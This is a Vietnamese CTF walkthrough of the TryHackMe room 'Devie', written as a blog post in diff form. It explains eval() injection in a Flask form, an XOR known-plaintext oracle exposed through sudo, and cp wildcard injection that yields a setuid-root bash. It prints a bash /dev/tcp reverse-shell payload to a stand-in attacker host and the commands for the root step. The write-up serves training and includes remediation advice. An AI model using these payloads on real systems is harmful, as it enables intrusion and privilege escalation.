@@ -1,0 +1,208 @@
+---
+title: 'Devie'
+description: 'Một app Flask giải toán đưa thẳng một trường form dạng chuỗi vào eval() để lấy reverse shell không cần xác thực; một encrypt.py chạy qua sudo trở thành oracle XOR known-plaintext để khôi phục mật khẩu người dùng kế tiếp; và một job backup của root chạy cp * gục trước wildcard injection cộng với một bash setuid được giữ nguyên mode.'
+date: 2026-04-02
+platform: tryhackme
+room: 'Devie'
+roomUrl: 'https://tryhackme.com/room/devie'
+difficulty: medium
+tags:
+  - 'web'
+  - 'rce'
+  - 'crypto'
+  - 'linux'
+  - 'privesc'
+  - 'sudo'
+vulnClasses:
+  - 'insecure command execution'
+  - 'reversible secret storage'
+  - 'wildcard injection'
+translation: done
+draft: false
+---
+
+## **Devie —** **`eval()`** **Thành RCE, Một Oracle XOR Tự Phục Vụ, Và Một** **`cp`** **Wildcard Lên Root**
+
+_Một walkthrough của phòng "Devie" trên TryHackMe. Một app Flask "Math" nhỏ tự cung cấp mã nguồn của nó, và đọc mã nguồn để lộ ra một phương thức đưa thẳng một chuỗi thô vào_ _`eval()`_ _— một reverse shell không cần xác thực. Từ đó một script "mã hóa" chạy được qua_ _`sudo`_ _biến thành một oracle known-plaintext làm lộ mật khẩu của người dùng kế tiếp, và một job backup của root dùng glob_ _`cp _`\* _bị bẻ thành một shell setuid-root._
+
+> Devie là phòng huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên một mục tiêu luyện tập hợp pháp. Các flag và mật khẩu khôi phục được đã được che. Các giá trị hiển thị dưới dạng `<redacted>` hoặc `THM{<redacted>}` là thật trên máy nhưng được giữ kín ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Cổng 5000 chạy một app Flask "Math" tự công bố mã nguồn của nó → route bisection dựng `eval(xa + " + " + xb)` từ một **trường chuỗi không được kiểm tra**, nên một trường payload cho ra một **reverse shell không cần xác thực với tư cách** **`bruce`** (flag 1) → `sudo -l` cho phép `bruce` chạy `/opt/encrypt.py` với tư cách `gordon`; script này XOR với một key cố định, nên đưa vào một **plaintext đã biết** sẽ khôi phục được keystream và giải mã mật khẩu đã lưu của `gordon` → `su gordon` (flag 2) → một job backup của root chạy `cp *` trong một thư mục mà `gordon` ghi được, nên thả một file `--preserve=mode` cạnh một `bash` đã gắn cờ setuid khiến root sao chép ra một **shell setuid-root** → `./bash -p` → **root**.
+
+Ba lỗi, mỗi lỗi một chặng: code injection, một oracle crypto đảo ngược được, và một wildcard biến một bản backup thành rootkit.
+
+</Callout>
+
+### **Mục tiêu**
+
+```bash
+export IP=<target-ip>
+```
+
+Hai cổng: SSH và một Werkzeug dev server ở 5000.
+
+```text
+22/tcp   open  ssh     OpenSSH 8.2p1 Ubuntu
+5000/tcp open  http    Werkzeug httpd 2.1.2 (Python 3.8.10)   |_http-title: Math
+```
+
+Trang web giải các bài toán (nghiệm bậc hai, số nguyên tố, chia đôi) và sốt sắng cung cấp luôn `source.zip` của chính nó. Đọc mã nguồn là con đường nhanh nhất tới lỗ hổng:
+
+```bash
+unzip source.zip
+# math/app.py  math/quadratic.py  math/prime.py  math/bisection.py  math/templates/index.html
+```
+
+### **Lỗ hổng — một trường là chuỗi, và chuỗi đó bị** **`eval()`**
+
+Ba form nhập liệu trông giống nhau, nhưng không phải vậy. `quadratic.py` và `prime.py` ép mọi trường thành `FloatField`, nên bất cứ thứ gì bạn gửi đều biến thành số. `bisection.py` thì giữ các trường của nó là `StringField`:
+
+```python
+# bisection.py
+class InputForm3(Form):
+    xa = StringField(default=1, validators=[validators.InputRequired()])
+    xb = StringField(default=3, validators=[validators.InputRequired()])
+```
+
+Và `app.py` đưa những chuỗi thô đó vào `eval()`:
+
+```python
+# app.py (bisection route)
+added = xa + " + " + xb
+c = eval(added)          # xa, xb are attacker-controlled strings
+```
+
+<Callout type="insight">
+
+Các trường float an toàn một cách tình cờ — việc ép về `float()` loại bỏ mọi thứ không phải là số. Trường bisection là kẻ lạc loài: nó vẫn là một **chuỗi** và rơi vào trong `eval()` mà không có kiểm tra nào. `eval()` không chỉ làm số học; nó thực thi Python tùy ý. Vậy nên `xa` có thể là `__import__('os').system(...)` và phần đuôi "+ xb" bị vô hiệu hóa bằng một dấu `#` comment ở cuối. Kiểu dữ liệu đầu vào _chính là_ lớp bảo vệ — và đúng một form đã quên nó.
+
+</Callout>
+
+### **Bước 1 —** **`eval()`** **injection thành shell với tư cách** **`bruce`**
+
+Mở một listener, rồi gửi form bisection với một payload reverse shell trong `xa` (dấu `#` comment out phần còn lại của biểu thức):
+
+```bash
+# attacker
+nc -lvnp 4444
+```
+
+```text
+__import__('os').system("bash -c 'bash -i >& /dev/tcp/$ATTACKER_IP/4444 0>&1'")#
+```
+
+Server kết nối ngược về với tư cách `bruce`, và flag đầu tiên nằm trong thư mục home của anh ta:
+
+```text
+connect to [$ATTACKER_IP] from (UNKNOWN) [$IP]
+bruce@ip-10-x-x-x:~$ cat flag1.txt
+THM{<redacted>}
+```
+
+### **Bước 2 — biến một "bộ mã hóa" chạy được qua** **`sudo`** **thành oracle known-plaintext**
+
+Một file `note` trong home của `bruce` nói rằng `gordon` đã lưu mật khẩu bằng một sơ đồ tự chế "XOR rồi base64" và để lại bộ mã hóa trong `/opt/`:
+
+```text
+I have encoded my password using the super secure XOR format.
+...you can use my script located in the /opt/ directory.
+For now look at this super secure string:
+NEUEDTIeN1MRDg5K
+```
+
+`sudo -l` cho thấy đúng đòn bẩy ta cần — `bruce` được phép chạy bộ mã hóa đó **với tư cách** **`gordon`**:
+
+```text
+User bruce may run the following commands on ip-10-x-x-x:
+    (gordon) NOPASSWD: /usr/bin/python3 /opt/encrypt.py
+```
+
+<Callout type="insight">
+
+XOR với một key cố định là **đảo ngược được**, và script này là một oracle mã hóa miễn phí. Mã hóa một plaintext dài đã biết (ví dụ một chuỗi toàn `a`) rồi XOR kết quả ngược lại với chính plaintext đó để khôi phục **keystream** từng byte một. Có key trong tay, base64-decode chuỗi đã lưu của `gordon` rồi XOR nó với cùng keystream để ra mật khẩu của anh ta — không cần crack, chỉ là đại số.
+
+</Callout>
+
+Đưa cho oracle một plaintext đã biết và lấy output của nó:
+
+```text
+$ sudo -u gordon /usr/bin/python3 /opt/encrypt.py
+Enter a password to encrypt: aaaaaaaaaaaaaaaaaaa
+EhQRBBMSBAITBBUKBBgZDhMZDg==
+```
+
+Khôi phục keystream từ đó rồi áp nó lên `NEUEDTIeN1MRDg5K` cho ra mật khẩu của `gordon`, mà `su` chấp nhận:
+
+```bash
+su gordon
+# Password: <redacted>
+gordon@ip-10-x-x-x:~$ cat flag2.txt
+THM{<redacted>}
+```
+
+### **Bước 3 — wildcard injection trong một job backup của root**
+
+`gordon` không dùng được `sudo`, nhưng các thư mục `reports/` và `backups/` của anh ta ghi được và một job của root định kỳ **sao chép nội dung của chúng**. Các ghi chú trong report thậm chí còn khoe về một "XOR script" và việc chia sẻ thư mục với Bruce — phần thưởng thật sự là job backup chạy `cp *` với tư cách root, và một `*` không được trích dẫn sẽ bung các tên file do người dùng kiểm soát thành **đối số**.
+
+<Callout type="insight">
+
+`cp` của GNU có cờ `--preserve=mode` sao chép các bit quyền của file — bao gồm cả bit **setuid** — sang đích. Nếu một `cp *` của root chạy trong một thư mục bạn kiểm soát, hãy tạo một file có tên đúng là `--preserve=mode`; glob sẽ đưa nó cho `cp` như một tùy chọn. Thả một bản sao `bash` đã gắn cờ setuid cạnh nó, và bản sao của root sẽ trở thành một `bash` setuid thuộc sở hữu của root.
+
+</Callout>
+
+Dàn ba nguyên liệu — một bản `bash`, bit setuid của nó, và tùy-chọn-dưới-dạng-tên-file:
+
+```bash
+cp /bin/bash .
+chmod +xs bash
+echo "" > "--preserve=mode"
+```
+
+Khi job của root glob thư mục, nó chạy tương đương với `cp --preserve=mode ... bash ...`, tạo ra một `bash` setuid-root. Chạy nó với `-p` để giữ euid đã nâng:
+
+```bash
+./bash -p
+bash-5.0# whoami
+root
+bash-5.0# cat /root/root.txt
+THM{<redacted>}
+```
+
+`eval()` → `bruce` → oracle XOR → `gordon` → `cp` wildcard → root.
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`) chỉ riêng cho điểm vào, và chuỗi kết thúc ở root đầy đủ:
+
+- **Thực thi mã từ xa không cần xác thực** — một trường form duy nhất chạm tới `eval()`, nên bất kỳ khách truy cập nào cũng chạy được Python tùy ý với tư cách web user.
+- **Lưu trữ bí mật đảo ngược được** — một "mã hóa" XOR tự chế cộng với một oracle lộ qua `sudo` làm rò rỉ mật khẩu một người dùng một cách tất định.
+- **Wildcard injection lên root** — một backup của root chạy `cp *` trên một thư mục kẻ tấn công ghi được leo thang thành một shell setuid-root.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Đừng bao giờ gọi** **`eval()`** **trên dữ liệu request.** Parse hai cận bằng `float()`/`int()` (như các form khác đã làm), hoặc dùng `ast.literal_eval` chỉ cho literal. Định kiểu cho trường chính là cách khắc phục.
+2. **Đừng tự chế crypto, và đừng phơi nó ra qua** **`sudo`\*\***.\*\* Lưu bí mật bằng một KDF thực thụ; một sơ đồ XOR đảo ngược được cộng với một oracle mã hóa tự phục vụ tương đương với việc công khai mật khẩu.
+3. **Trích dẫn glob và cố định đường dẫn trong các job quyền cao.** Dùng `cp -- ./*` hoặc một danh sách file tường minh, chạy backup từ một thư mục người dùng không ghi được, và tránh hoàn toàn các wildcard `cp`/`tar`/`rsync` có thể bị tiêm cờ.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **`eval()`** **không bao giờ "chỉ là toán".** Các trường float an toàn chỉ vì việc ép kiểu loại bỏ thứ không phải số; đúng một trường chuỗi đã biến cả app thành một trình thông dịch.
+- **Đọc mã nguồn mà họ trao cho bạn.** `source.zip` biến việc săn lỗi thành một bản diff ba dòng giữa các form an toàn và form nguy hiểm.
+- **Một sơ đồ đảo ngược được cộng với một oracle bằng plaintext.** XOR với một plaintext đã biết là một bài khôi phục keystream kinh điển — không cần brute force.
+- **Một** **`*`** **không trích dẫn là một danh sách đối số.** Một job backup "vô hại" biến thành leo thang đặc quyền ngay khi một người dùng có thể đặt tên các file mà nó sao chép.
+
+Cảm ơn bạn đã đọc. Devie xâu chuỗi ba sai lầm nhỏ, kinh điển — một `eval()` lạc lõng, crypto tự chế, và một job root dùng glob — thành một chuỗi anonymous-to-root gọn gàng.
